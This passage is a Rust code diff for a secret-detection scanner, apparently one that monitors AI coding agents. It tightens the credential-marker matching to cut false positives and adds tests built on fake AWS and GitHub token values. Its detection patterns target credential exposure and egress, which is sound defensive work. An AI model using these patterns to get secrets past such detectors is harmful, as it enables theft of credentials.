@@ -185,41 +185,74 @@ pub fn inspect_secret_like_file(path: &str) -> Option<SecretContentFileMatch> {
     // controls whether the `hits` weight is added once on match or once per
     // present marker (the legacy `env`-block shape). Markers and mode are
     // already lowercased by `CveDetectionParams::new_from_json`.
-    for signature in vuln_detector_params::secret_content_signatures() {
+    let params = vuln_detector_params::params();
+    let window = params.secret_value_shape_window_bytes;
+    let min_hits = params.secret_content_min_hits;
+    for signature in &params.secret_content_signatures {
         if signature.markers.is_empty() {
             continue;
         }
-        // The same per-occurrence qualification as the transcript scan
-        // (`marker_present`): a value prefix needs a real token body, an
-        // assignment marker a real value (2026-11-04: `${{ secrets.X }}`
+        // An occurrence counts when it passes the same qualification as the
+        // transcript scan (a value prefix needs a real token body, an
+        // assignment marker a real value: 2026-11-04, `${{ secrets.X }}`
         // references in a workflow and the empty values of a `.env.example`
-        // read as AWS credentials, FP-MAC-50 / FP-MAC-54).
-        let present = |marker: &str| marker_present(&normalized, marker, SignatureKind::Secret);
-        let matched = if signature.mode == "all" {
-            signature
-                .markers
-                .iter()
-                .all(|marker| present(marker.as_str()))
-        } else {
-            signature
-                .markers
-                .iter()
-                .any(|marker| present(marker.as_str()))
+        // read as AWS credentials, FP-MAC-50 / FP-MAC-54) AND the signature's
+        // value shape follows it, its value is not a placeholder and an
+        // unquoted value's key opens its line (FP-MAC-28: a placeholder, a
+        // minified JavaScript key, a code identifier in a vendor's document).
+        let rule = OccurrenceRule {
+            value_shape: signature.value_shape.as_ref(),
+            key_shape: signature.key_shape.as_ref(),
+            placeholder_values: &signature.placeholder_values,
         };
+        let present = |marker: &str, set: &[String]| {
+            secret_marker_present(
+                &normalized,
+                marker,
+                &longer_markers_ending_with(marker, set),
+                rule,
+                window,
+            )
+        };
+        let markers = &signature.markers;
+        let (matched, signature_hits) = if signature.mode == "all" {
+            let all = markers.iter().all(|marker| present(marker, markers));
+            let hits = if signature.per_marker {
+                signature.hits * markers.len()
+            } else {
+                signature.hits
+            };
+            (all, hits)
+        } else if signature.per_marker {
+            let mut found = false;
+            let mut hits = 0usize;
+            for marker in markers {
+                if present(marker, markers) {
+                    found = true;
+                    hits += signature.hits;
+                    // At the threshold the signature holds all it can add to
+                    // a decision (every consumer compares the hits with 0 and
+                    // with the threshold): its other markers are not read.
+                    if hits >= min_hits {
+                        break;
+                    }
+                }
+            }
+            (found, hits)
+        } else {
+            (
+                markers.iter().any(|marker| present(marker, markers)),
+                signature.hits,
+            )
+        };
+        let required = &signature.requires_any_of;
+        let matched = matched
+            && (required.is_empty() || required.iter().any(|marker| present(marker, required)));
         if !matched {
             continue;
         }
-        if signature.per_marker {
-            for marker in &signature.markers {
-                if present(marker.as_str()) {
-                    labels.insert(signature.label.clone());
-                    secret_hits += signature.hits;
-                }
-            }
-        } else {
-            labels.insert(signature.label.clone());
-            secret_hits += signature.hits;
-        }
+        labels.insert(signature.label.clone());
+        secret_hits += signature_hits;
     }
 
     let basename = path
@@ -492,7 +525,7 @@ const MIN_SECRET_VALUE_BODY_LEN: usize = 8;
 /// URL/assignment marker (`//registry.npmjs.org/:_authtoken=`).
 ///
 /// Value-prefix markers require a plausible high-entropy body after them (see
-/// [`marker_followed_by_real_secret_body`]); every other marker kind is
+/// [`real_secret_body_at`]); every other marker kind is
 /// evidence on its own and keeps the plain substring semantics. The shape test
 /// is deliberately structural, not a hardcoded vendor list: no whitespace,
 /// does not start with `-` (excludes PEM headers), short, and ends in a token
@@ -512,11 +545,12 @@ fn is_secret_body_char(c: char) -> bool {
     c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.')
 }
 
-/// True when at least one occurrence of value-prefix `marker` in `normalized`
-/// is immediately followed by a plausible real token body: a run of
-/// [`is_secret_body_char`] at least [`MIN_SECRET_VALUE_BODY_LEN`] long that
-/// contains BOTH a letter and a digit. This rejects the two canonical false
-/// positives the transcript scanner was tripping on:
+/// True when `after`, the text right after a value-prefix marker (cut at the
+/// window, see [`secret_marker_present`]), opens with a plausible real token
+/// body: a run of [`is_secret_body_char`] at least
+/// [`MIN_SECRET_VALUE_BODY_LEN`] long that contains BOTH a letter and a
+/// digit. This rejects the two canonical false positives the transcript
+/// scanner was tripping on:
 ///   - masked displays (`gho_************************************` from
 ///     `gh auth status`, `ghp_XXXXXXXXXXXX`, `sk-ant-****`) -- the body is
 ///     empty or single-class (no digit, or no letter); and
@@ -526,23 +560,13 @@ fn is_secret_body_char(c: char) -> bool {
 ///
 /// Real base62 credentials always carry both letters and digits, so the check
 /// keeps every genuine exposure while dropping masks and mentions.
-fn marker_followed_by_real_secret_body(normalized: &str, marker: &str) -> bool {
-    let mut from = 0usize;
-    while let Some(rel) = normalized[from..].find(marker) {
-        let body_start = from + rel + marker.len();
-        let body: String = normalized[body_start..]
-            .chars()
-            .take_while(|c| is_secret_body_char(*c))
-            .collect();
-        let has_alpha = body.chars().any(|c| c.is_ascii_alphabetic());
-        let has_digit = body.chars().any(|c| c.is_ascii_digit());
-        if body.len() >= MIN_SECRET_VALUE_BODY_LEN && has_alpha && has_digit {
-            return true;
-        }
-        // Advance past this occurrence (at least one byte) to find the next.
-        from = body_start.max(from + rel + 1);
-    }
-    false
+fn real_secret_body_at(after: &str) -> bool {
+    let body = after
+        .find(|c: char| !is_secret_body_char(c))
+        .map_or(after, |end| &after[..end]);
+    let has_alpha = body.chars().any(|c| c.is_ascii_alphabetic());
+    let has_digit = body.chars().any(|c| c.is_ascii_digit());
+    body.len() >= MIN_SECRET_VALUE_BODY_LEN && has_alpha && has_digit
 }
 
 /// An assignment marker names a credential key with its assignment
@@ -554,9 +578,9 @@ fn marker_is_assignment(marker: &str) -> bool {
     matches!(marker.trim_end().chars().last(), Some('=') | Some(':'))
 }
 
-/// True when at least one occurrence of assignment `marker` in `normalized`
-/// is followed by a value: after optional blanks and an opening quote, a
-/// run that is not empty, not a reference to a value held elsewhere
+/// True when `after`, the text right after an assignment marker (cut at the
+/// window), opens with a value: after optional blanks and an opening quote, a run that is not
+/// empty, not a reference to a value held elsewhere
 /// (`${{ secrets.AWS_SECRET_ACCESS_KEY }}`, `${VAR}`, `$VAR`, `%VAR%`,
 /// `{{ var }}`, `<your key>`), not a masked display (`****`, `xxxx`) and not
 /// a literal null (`null`, `none`, `nil`, `~`). The key name with nothing
@@ -564,24 +588,246 @@ fn marker_is_assignment(marker: &str) -> bool {
 /// `VITE_AWS_REGION=`) or a CI workflow handing a secret through its own
 /// store read as credentials on their way out (the operator Mac,
 /// 2026-10-29 and 2026-11-03: FP-MAC-50's workflow files, FP-MAC-54's
-/// example files). What the value is (a real key or `your_key_here`) is not
-/// decided here: an assigned value of a credential-shaped key counts.
-fn assignment_marker_has_value(normalized: &str, marker: &str) -> bool {
+/// example files). What the value is (a real key or `your_key_here`) is the
+/// signature's value shape to decide (`value_shape`, FP-MAC-28).
+fn assigned_value_at(after: &str) -> bool {
+    let rest = after.trim_start_matches([' ', '\t']);
+    let rest = rest.strip_prefix(['"', '\'']).unwrap_or(rest);
+    let value: &str = rest
+        .split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ',' | ';'))
+        .next()
+        .unwrap_or("");
+    assignment_value_is_real(value)
+}
+
+/// True when a YAML key followed by `after` (cut at the window) holds its
+/// value as a block on the following lines: nothing after the key on its line, and the next
+/// non-blank line indented or a sequence item (`clusters:` then
+/// `- cluster:` in a kubeconfig). [`assigned_value_at`] reads the key's own
+/// line only, so since assignment markers needed a value (FP-MAC-54) the
+/// `kube` signature, whose markers are three YAML keys, no longer matched a
+/// kubeconfig in block style, the shape `kubectl config view` writes.
+fn yaml_block_follows(after: &str) -> bool {
+    let rest = after.trim_start_matches([' ', '\t']);
+    let Some(rest) = rest
+        .strip_prefix("\r\n")
+        .or_else(|| rest.strip_prefix('\n'))
+    else {
+        return false;
+    };
+    let next = rest
+        .lines()
+        .find(|line| !line.trim().is_empty())
+        .unwrap_or("");
+    next.starts_with([' ', '\t']) || next.starts_with("- ")
+}
+
+/// Whether an occurrence of secret `marker`, followed by `after`, qualifies by
+/// the marker's own form: a value prefix needs a real token body
+/// ([`real_secret_body_at`]), an assignment marker an assigned value
+/// ([`assigned_value_at`]), on its line or, for a YAML key, as a block below
+/// it ([`yaml_block_follows`]); any other marker (a PEM header, a key name of
+/// a structured file) is evidence on its own.
+fn secret_marker_occurrence_qualifies(marker: &str, after: &str) -> bool {
+    if marker_is_value_prefix(marker) {
+        real_secret_body_at(after)
+    } else if marker_is_assignment(marker) {
+        assigned_value_at(after) || (marker.trim_end().ends_with(':') && yaml_block_follows(after))
+    } else {
+        true
+    }
+}
+
+/// The text right after a marker occurrence ending at `end`, cut at `window`
+/// bytes (on a character boundary). Every per-occurrence read (the token
+/// body, the assigned value, a YAML block's next line, the value shape)
+/// reads this and nothing past it, so one occurrence costs at most `window`
+/// and a file at most its occurrences times `window`. Before the cut a file
+/// of a marker repeated with no delimiter was read to its end once per
+/// occurrence.
+fn text_after(normalized: &str, end: usize, window: usize) -> &str {
+    let mut cut = end.saturating_add(window).min(normalized.len());
+    while !normalized.is_char_boundary(cut) {
+        cut -= 1;
+    }
+    &normalized[end..cut]
+}
+
+/// The markers of `set` longer than `marker` that end with it: at a position
+/// where one of them matches, the occurrence is theirs.
+fn longer_markers_ending_with<'a>(marker: &str, set: &'a [String]) -> Vec<&'a str> {
+    set.iter()
+        .map(String::as_str)
+        .filter(|other| other.len() > marker.len() && other.ends_with(marker))
+        .collect()
+}
+
+/// What a signature asks of each occurrence of its markers beyond the
+/// marker's own qualification. The transcript scan asks nothing
+/// ([`OccurrenceRule::NONE`]).
+#[derive(Clone, Copy)]
+struct OccurrenceRule<'a> {
+    /// `value_shape`, compiled anchored: the text after the marker.
+    value_shape: Option<&'a regex::Regex>,
+    /// `key_shape`, compiled anchored at both ends: the text from the start
+    /// of the marker's line to the marker, for an unquoted value.
+    key_shape: Option<&'a regex::Regex>,
+    /// `placeholder_values`: values that are documentation.
+    placeholder_values: &'a [String],
+}
+
+impl OccurrenceRule<'_> {
+    const NONE: OccurrenceRule<'static> = OccurrenceRule {
+        value_shape: None,
+        key_shape: None,
+        placeholder_values: &[],
+    };
+}
+
+/// The value after an assignment marker, as `placeholder_values` reads it:
+/// the content of a quoted literal, else the run up to a blank, a quote, a
+/// `,` or a `;`. Blanks before it are skipped.
+fn value_after(after: &str) -> &str {
+    let rest = after.trim_start_matches([' ', '\t']);
+    if let Some(quote) = rest.chars().next().filter(|c| matches!(c, '"' | '\'')) {
+        let inner = &rest[1..];
+        return inner.find(quote).map_or(inner, |close| &inner[..close]);
+    }
+    rest.find(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ',' | ';'))
+        .map_or(rest, |end| &rest[..end])
+}
+
+/// True when `after` opens (past blanks) with a quoted literal: it counts
+/// wherever its key stands.
+fn value_is_quoted(after: &str) -> bool {
+    after
+        .trim_start_matches([' ', '\t'])
+        .starts_with(['"', '\''])
+}
+
+/// True when `value` matches one of `patterns`: `*x*` holds `x`, `*x` ends
+/// with it, `x*` opens with it, `x` equals it.
+fn value_is_placeholder(value: &str, patterns: &[String]) -> bool {
+    patterns.iter().any(|pattern| {
+        let leading = pattern.starts_with('*');
+        let trailing = pattern.len() > 1 && pattern.ends_with('*');
+        let inner = &pattern[usize::from(leading)..pattern.len() - usize::from(trailing)];
+        match (leading, trailing) {
+            (true, true) => value.contains(inner),
+            (true, false) => value.ends_with(inner),
+            (false, true) => value.starts_with(inner),
+            (false, false) => value == inner,
+        }
+    })
+}
+
+/// The text before the marker starting at `start`, read within `window`
+/// bytes, and the part of it on the marker's line: `None` when that line
+/// starts further back than the window (a minified file's one long line).
+fn text_before(normalized: &str, start: usize, window: usize) -> (&str, Option<&str>) {
+    let mut low = start.saturating_sub(window);
+    while !normalized.is_char_boundary(low) {
+        low += 1;
+    }
+    let before = &normalized[low..start];
+    let line = match before.rfind('\n') {
+        Some(newline) => Some(&before[newline + 1..]),
+        None if low == 0 => Some(before),
+        None => None,
+    };
+    (before, line)
+}
+
+/// True when the text from the start of the marker's line to the marker
+/// matches `key_shape`. A key whose line starts further back than the window
+/// does not open a line.
+fn key_opens_line(line: Option<&str>, key_shape: &regex::Regex) -> bool {
+    line.is_some_and(|line| key_shape.is_match(line))
+}
+
+/// True when `value` repeats its own key: the word the marker ends (the
+/// letters, digits and `_` just before it, then the marker without its
+/// assignment punctuation) equals the value. `auth_token=auth_token or ...`
+/// passes a variable along; `oauth_token=OAUTH_TOKEN` in a docstring names
+/// the slot. Neither is a secret.
+fn value_echoes_its_key(before: &str, marker: &str, value: &str) -> bool {
+    let word_start = before
+        .rfind(|c: char| !(c.is_ascii_alphanumeric() || c == '_'))
+        .map_or(0, |i| i + 1);
+    let key_tail = marker.trim_end_matches(['=', ':', '"', '\'', ' ', '\t']);
+    let key_head = &before[word_start..];
+    !value.is_empty()
+        && value.len() == key_head.len() + key_tail.len()
+        && value.starts_with(key_head)
+        && value.ends_with(key_tail)
+}
+
+/// True when at least one occurrence of secret `marker` in `normalized`
+/// qualifies ([`secret_marker_occurrence_qualifies`]) and passes the
+/// signature's `rule`: its value shape follows it, its value is not a
+/// placeholder, and an unquoted value's key opens its line (`key_shape`).
+/// All are read on the same occurrence, within `window` bytes of it
+/// ([`text_after`], [`key_opens_line`]): a reference on one line and an
+/// identifier on another never add up to a credential.
+///
+/// An occurrence that ends where a longer marker of the same signature
+/// (`longer`) also ends is that marker's: one assignment is one occurrence,
+/// so `ACCESS_TOKEN=` counts for `access_token=` and not again for
+/// `token=`, and a single example line in a vendor document does not reach
+/// the hit threshold on its own.
+fn secret_marker_present(
+    normalized: &str,
+    marker: &str,
+    longer: &[&str],
+    rule: OccurrenceRule<'_>,
+    window: usize,
+) -> bool {
     let mut from = 0usize;
-    while let Some(rel) = normalized[from..].find(marker) {
-        let value_start = from + rel + marker.len();
-        let rest = normalized[value_start..].trim_start_matches([' ', '\t']);
-        let rest = rest.strip_prefix(['"', '\'']).unwrap_or(rest);
-        let value: &str = rest
-            .split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ',' | ';'))
-            .next()
-            .unwrap_or("");
-        if assignment_value_is_real(value) {
+    while let Some(rel) = normalized.get(from..).and_then(|rest| rest.find(marker)) {
+        let start = from + rel;
+        let end = start + marker.len();
+        let claimed = longer
+            .iter()
+            .any(|other| normalized[..end].ends_with(other));
+        if !claimed && occurrence_counts(normalized, marker, start, end, rule, window) {
             return true;
         }
-        from = value_start.max(from + rel + 1);
+        // Advance past this occurrence (at least one byte) to find the next.
+        from = end.max(start + 1);
     }
     false
+}
+
+fn occurrence_counts(
+    normalized: &str,
+    marker: &str,
+    start: usize,
+    end: usize,
+    rule: OccurrenceRule<'_>,
+    window: usize,
+) -> bool {
+    let after = text_after(normalized, end, window);
+    if !secret_marker_occurrence_qualifies(marker, after) {
+        return false;
+    }
+    if rule.value_shape.is_some_and(|shape| !shape.is_match(after)) {
+        return false;
+    }
+    if !rule.placeholder_values.is_empty()
+        && value_is_placeholder(value_after(after), rule.placeholder_values)
+    {
+        return false;
+    }
+    // Where an unquoted value counts (`key_shape`), and the key echo that
+    // belongs to it: a quoted literal is a value wherever its key stands.
+    match rule.key_shape {
+        Some(key_shape) if !value_is_quoted(after) => {
+            let (before, line) = text_before(normalized, start, window);
+            key_opens_line(line, key_shape)
+                && !value_echoes_its_key(before, marker, value_after(after))
+        }
+        _ => true,
+    }
 }
 
 fn assignment_value_is_real(value: &str) -> bool {
@@ -749,22 +995,18 @@ fn bait_marker_present(normalized: &str, marker: &str) -> bool {
 
 /// Whether `marker` is present in `normalized` as a real signal.
 ///
-/// Secret value-prefix markers additionally require a plausible token body
-/// (masked displays and bare-prefix mentions are rejected -- see
-/// [`marker_followed_by_real_secret_body`]); an assignment marker needs an
-/// assigned value ([`assignment_marker_has_value`]); other secret markers
-/// keep plain substring semantics. Bait markers are qualified per occurrence
-/// by [`bait_marker_present`].
-fn marker_present(normalized: &str, marker: &str, kind: SignatureKind) -> bool {
+/// Secret markers are qualified per occurrence by their own form
+/// ([`secret_marker_occurrence_qualifies`]: masked displays and bare-prefix
+/// mentions are rejected, an assignment needs an assigned value); transcript
+/// signatures carry no value shape; the read after each occurrence is cut at
+/// the same window as the file scan's. Bait markers are qualified per
+/// occurrence by [`bait_marker_present`].
+fn marker_present(normalized: &str, marker: &str, kind: SignatureKind, window: usize) -> bool {
     match kind {
         SignatureKind::PromptInjection => bait_marker_present(normalized, marker),
-        SignatureKind::Secret if marker_is_value_prefix(marker) => {
-            marker_followed_by_real_secret_body(normalized, marker)
+        SignatureKind::Secret => {
+            secret_marker_present(normalized, marker, &[], OccurrenceRule::NONE, window)
         }
-        SignatureKind::Secret if marker_is_assignment(marker) => {
-            assignment_marker_has_value(normalized, marker)
-        }
-        SignatureKind::Secret => normalized.contains(marker),
     }
 }
 
@@ -779,7 +1021,7 @@ fn marker_present(normalized: &str, marker: &str, kind: SignatureKind) -> bool {
 /// never a transcript excerpt.
 fn match_signatures_in_text(
     text: &str,
-    signatures: &[vuln_detector_params::SecretContentSignatureJSON],
+    signatures: &[crate::agent_visibility_params::TranscriptSignatureJSON],
     kind: SignatureKind,
 ) -> TranscriptSecretExposure {
     if text.is_empty() {
@@ -789,6 +1031,7 @@ fn match_signatures_in_text(
     // markers are public tunable strings and are safe to name.
     let capture_markers = kind == SignatureKind::PromptInjection;
     let normalized = text.to_ascii_lowercase();
+    let window = vuln_detector_params::secret_value_shape_window_bytes();
     let mut labels = BTreeSet::new();
     let mut matched_markers = BTreeSet::new();
     let mut hits: u64 = 0;
@@ -800,19 +1043,19 @@ fn match_signatures_in_text(
             signature
                 .markers
                 .iter()
-                .all(|marker| marker_present(&normalized, marker.as_str(), kind))
+                .all(|marker| marker_present(&normalized, marker.as_str(), kind, window))
         } else {
             signature
                 .markers
                 .iter()
-                .any(|marker| marker_present(&normalized, marker.as_str(), kind))
+                .any(|marker| marker_present(&normalized, marker.as_str(), kind, window))
         };
         if !matched {
             continue;
         }
         if signature.per_marker {
             for marker in &signature.markers {
-                if marker_present(&normalized, marker.as_str(), kind) {
+                if marker_present(&normalized, marker.as_str(), kind, window) {
                     labels.insert(signature.label.clone());
                     hits += signature.hits as u64;
                     if capture_markers {
@@ -825,7 +1068,7 @@ fn match_signatures_in_text(
             hits += signature.hits as u64;
             if capture_markers {
                 for marker in &signature.markers {
-                    if marker_present(&normalized, marker.as_str(), kind) {
+                    if marker_present(&normalized, marker.as_str(), kind, window) {
                         matched_markers.insert(marker.clone());
                     }
                 }
@@ -985,16 +1228,25 @@ mod tests {
     }
 
     /// The other half of FP-CI-21: every assignment shape a credential takes
-    /// (INI, shell and dotenv, JSON, YAML) still labels `aws`.
+    /// (INI, shell and dotenv, JSON, YAML) still labels `aws`. The values
+    /// carry the shape of a key id or of a secret access key (FP-MAC-28): a
+    /// truncated secret is not one.
     #[test]
     fn aws_key_assignments_label_aws_in_every_shape() {
         for (name, body) in [
             ("env", "export AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE\n"),
             (
                 "json",
-                "{\"aws_access_key_id\": \"AKIAIOSFODNN7EXAMPLE\", \"aws_secret_access_key\" : \"wJalrXUtnFEMI\"}\n",
+                "{\"aws_access_key_id\": \"AKIAIOSFODNN7EXAMPLE\", \"aws_secret_access_key\" : \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"}\n",
             ),
-            ("yaml", "aws_secret_access_key: wJalrXUtnFEMI/K7MDENG\n"),
+            (
+                "json_secret_only",
+                "{\"aws_secret_access_key\" : \"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"}\n",
+            ),
+            (
+                "yaml",
+                "aws_secret_access_key: wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\n",
+            ),
         ] {
             let path = unique_path(name, "");
             write_temp(&path, body);
@@ -1053,8 +1305,10 @@ mod tests {
         }
     }
 
-    /// The other half: a value assigned, in every quoting, still counts; a
-    /// placeholder word is a value (what it is cannot be told here).
+    /// The other half: a value assigned, in every quoting, still counts. A
+    /// placeholder word (`your_access_key_here`) counted until FP-MAC-28; the
+    /// `aws` value shape tells it apart now
+    /// (`placeholders_and_names_are_not_credentials`).
     #[test]
     fn credential_keys_with_an_assigned_value_still_count() {
         for (name, body) in [
@@ -1066,10 +1320,6 @@ mod tests {
                 "quoted",
                 "AWS_SECRET_ACCESS_KEY=\"wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\"\n",
             ),
-            (
-                "placeholder_word",
-                "aws_access_key_id = your_access_key_here\n",
-            ),
         ] {
             let path = unique_path(name, "");
             write_temp(&path, body);
@@ -1079,6 +1329,813 @@ mod tests {
                 "{name}: {scan:?}"
             );
             cleanup(&path);
+        }
+    }
+
+    fn scan_body(name: &str, body: &str) -> Option<SecretContentFileMatch> {
+        let path = unique_path(name, "");
+        write_temp(&path, body);
+        let scan = inspect_secret_like_file(&path);
+        cleanup(&path);
+        scan
+    }
+
+    fn labels_of(scan: &Option<SecretContentFileMatch>) -> Vec<String> {
+        scan.as_ref()
+            .map(|s| s.secret_labels.clone())
+            .unwrap_or_default()
+    }
+
+    /// Obviously fake values with the shapes of real credentials.
+    const FAKE_AWS_KEY_ID: &str = "AKIAIOSFODNN7EXAMPLE";
+    const FAKE_AWS_SECRET: &str = "wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY";
+    const FAKE_GITHUB_TOKEN: &str = "ghp_0123456789abcdefghijklmnopqrstuvwxyz";
+
+    /// A fine-grained GitHub token's shape: `github_pat_`, 22 alphanumerics,
+    /// `_`, 59 alphanumerics.
+    fn fake_fine_grained_github_token() -> String {
+        format!("github_pat_{}_{}c", "0a".repeat(11), "1b".repeat(29))
+    }
+
+    /// FP-MAC-28 reproducer (operator Mac, 2026-11-17, core 2.3.3 from local
+    /// main): Claude Code unpacks its bundled skills into a temp tree, and a
+    /// vendor document on self-hosted sandboxes names its code identifiers
+    /// `auth_token=environment_key` and `work_secret=work.secret`. The `env`
+    /// markers `token=` and `secret=` counted them as two credentials, and the
+    /// agent writing its own document while it streamed to its model read as
+    /// CRITICAL `sensitive_material_egress`. Sanitized reconstruction: the
+    /// identifiers as recorded, the surrounding code in the same shapes.
+    #[test]
+    fn vendor_document_code_identifiers_are_not_env_credentials() {
+        let body = "# Self-hosted sandboxes\n\n\
+            Poll the environment for work with its key, then start one sandbox per item.\n\n\
+            ```python\n\
+            environment_key = os.environ[\"ENVIRONMENT_KEY\"]\n\
+            client = anthropic.AsyncAnthropic(\n    auth_token=environment_key,\n)\n\
+            worker = start(\n            work_id=work.id,\n            \
+            work_secret=work.secret,  # lets the worker mount the session's memory stores\n        )\n\
+            for work in client.beta.environments.work.poll(environment_id, auth_token=environment_key):\n    \
+            sandbox = start_sandbox(work_secret=work.secret, timeout=30)\n\
+            digest = dict(token=sha256(payload), secret=base64.b64decode(blob))\n\
+            db = connect(password=config.get(\"db\"), client_secret=settings.oauth.client_secret)\n\
+            ```\n\n\
+            ```javascript\n\
+            if (typeof opts.work_secret===\"string\" && opts.auth_token==null) { token=tokens[0]; }\n\
+            ```\n\n\
+            ```bash\n\
+            export GITHUB_TOKEN=ghp_...\n\
+            curl -H \"authorization: bearer $ENVIRONMENT_KEY\" https://api.example.com/v1/work\n\
+            ```\n";
+        let scan = scan_body("fp_mac_28_vendor_doc", body);
+        assert!(labels_of(&scan).is_empty(), "{scan:?}");
+        assert_eq!(scan.map(|s| s.secret_hits), Some(0));
+    }
+
+    /// FP-MAC-28, the stored tool result: minified JavaScript listing the
+    /// names of the environment variables a tool reads, as object keys
+    /// (`AWS_ACCESS_KEY_ID:()=>...`). `aws_access_key_id:` is a YAML
+    /// assignment marker, and `()=>NP` was an assigned value.
+    #[test]
+    fn minified_javascript_key_names_are_not_aws_credentials() {
+        let body = "var e={};n(e,{ANTHROPIC_BASE_URL:()=>LP,AWS_ACCESS_KEY_ID:()=>NP,\
+            AWS_CONFIG_FILE:()=>UP,AWS_SECRET_ACCESS_KEY:()=>QP});\
+            function c(o){return{AWS_REGION:o.region,AWS_ACCESS_KEY_ID:void 0,\
+            AWS_SECRET_ACCESS_KEY:void 0,AWS_SESSION_TOKEN:void 0}}\
+            const p={clis:[\"aws\"],placeholders:{AWS_ACCESS_KEY_ID:MV,AWS_SECRET_ACCESS_KEY:MV}};\n";
+        let scan = scan_body("fp_mac_28_minified_js", body);
+        assert!(!labels_of(&scan).iter().any(|l| l == "aws"), "{scan:?}");
+    }
+
+    /// FP-MAC-28, the first sighting (2.0.6): a bundled document holding the
+    /// placeholder `ghp_...`. A GitHub token is `ghp_` and 36 alphanumerics,
+    /// or `github_pat_` and 82 word characters; a placeholder, a mask or a
+    /// short example is not one.
+    #[test]
+    fn github_token_placeholders_are_not_git_credentials() {
+        for (name, body) in [
+            (
+                "ellipsis",
+                "curl -H \"Authorization: token ghp_...\" https://api.github.com/user\n",
+            ),
+            ("mask", "token: ghp_xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\n"),
+            ("words", "export GH_TOKEN=ghp_your_token_here_1234\n"),
+            (
+                "short",
+                "https://x-access-token:ghp_1234abcd5678efgh@github.com/org/repo.git\n",
+            ),
+            (
+                "fine_grained_ellipsis",
+                "Use a fine-grained token (github_pat_...).\n",
+            ),
+            (
+                "fine_grained_words",
+                "GITHUB_PAT=github_pat_your_fine_grained_token_2026\n",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == "git"),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// FP-MAC-28: the `aws` value shape. An access key id is `AKIA` / `ASIA`
+    /// and 16 alphanumerics, a secret access key 40 characters of base64;
+    /// a placeholder word, a short example or a mask is neither.
+    #[test]
+    fn aws_placeholders_are_not_aws_credentials() {
+        for (name, body) in [
+            (
+                "placeholder_word",
+                "aws_access_key_id = your_access_key_here\n",
+            ),
+            (
+                "placeholder_secret",
+                "aws_secret_access_key = your_secret_access_key_here\n",
+            ),
+            ("short_key_id", "AWS_ACCESS_KEY_ID=AKIAXXXXXXXX\n"),
+            (
+                "masked_secret",
+                "aws_secret_access_key: xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\n",
+            ),
+            (
+                "code_reference",
+                "aws_access_key_id = os.environ.get('AWS_ACCESS_KEY_ID')\n",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == "aws"),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// FP-MAC-28: the `env` rule (the owner's choice, 2026-11-22). An
+    /// unquoted value counts only when its key opens the line, after blanks
+    /// and a line opener (`export`, `set`, `setx`, `env`, `local`,
+    /// `readonly`, `declare`, `typeset`, `arg`, `run`, a list dash, systemd's
+    /// `Environment=`), ends at the end of a word but not at a `,` (a keyword
+    /// argument on its own line in a call), and does not repeat its own key.
+    /// A quoted literal counts wherever its key stands; the value has at
+    /// least 6 characters and is not a reference, a slot or a published
+    /// placeholder. Code and URLs put something else before the key.
+    #[test]
+    fn env_assignments_count_configuration_and_quoted_literals() {
+        for (name, body, counts) in [
+            ("identifier", "client(auth_token=environment_key)\n", false),
+            ("member_access", "start(work_secret=work.secret)\n", false),
+            ("call_with_digits", "digest(token=sha256(payload))\n", false),
+            (
+                "dotted_call",
+                "decode(secret=base64.b64decode(blob))\n",
+                false,
+            ),
+            ("index_at_line_start", "token=tokens[0]\n", false),
+            ("call_at_line_start", "TOKEN=get_token()\n", false),
+            ("comparison", "if(o.work_secret===\"string\"){}\n", false),
+            ("shell_reference", "API_TOKEN=${API_TOKEN}\n", false),
+            (
+                "command_substitution",
+                "API_TOKEN=$(vault read token)\n",
+                false,
+            ),
+            (
+                "windows_reference",
+                "set DB_PASSWORD=%DB_PASSWORD%\n",
+                false,
+            ),
+            ("slot", "secret=<your secret>\n", false),
+            ("template", "DB_PASSWORD={{ db_password }}\n", false),
+            ("too_short", "PASSWORD=pw12\n", false),
+            (
+                "url_query",
+                "GET /v1/me?access_token=ya29.a0Token0123&scope=read\n",
+                false,
+            ),
+            (
+                "keyword_unquoted",
+                "client(api_token=tok_live_0123456789)\n",
+                false,
+            ),
+            (
+                "keyword_quoted",
+                "client(api_token=\"tok_live_0123456789\")\n",
+                true,
+            ),
+            ("member_quoted", "cfg.token='tok_live_0123456789';\n", true),
+            ("dotenv", "DATABASE_PASSWORD=demo-db-pass-2026\n", true),
+            ("dotenv_word", "SECRET_TOKEN=demo_exfil_value\n", true),
+            ("quoted", "DB_PASSWORD=\"Sup3r-Secret!\"\n", true),
+            (
+                "hex",
+                "client_secret=8f14e45fceea167a5a36dedd4bea2543\n",
+                true,
+            ),
+            ("short_password", "password=hunter2\n", true),
+            (
+                "indented_bare_key",
+                "    API_TOKEN=tok_live_0123456789\n",
+                true,
+            ),
+            (
+                "kwarg_per_line",
+                "client = anthropic.AsyncAnthropic(\n    auth_token=environment_key,\n)\n",
+                false,
+            ),
+            (
+                "indented_export",
+                "    export API_TOKEN=tok_live_0123456789\n",
+                true,
+            ),
+            (
+                "dockerfile_env",
+                "ENV API_TOKEN=tok_live_0123456789\n",
+                true,
+            ),
+            ("export", "export API_TOKEN=tok_live_0123456789\n", true),
+            ("set", "set DB_PASSWORD=hunter22\n", true),
+            ("compose_list", "  - DB_PASSWORD=hunter22\n", true),
+            (
+                "powershell",
+                "$env:API_TOKEN=\"tok_live_0123456789\"\n",
+                true,
+            ),
+            ("properties", "spring.datasource.password=hunter22\n", true),
+        ] {
+            let scan = scan_body(name, body);
+            assert_eq!(
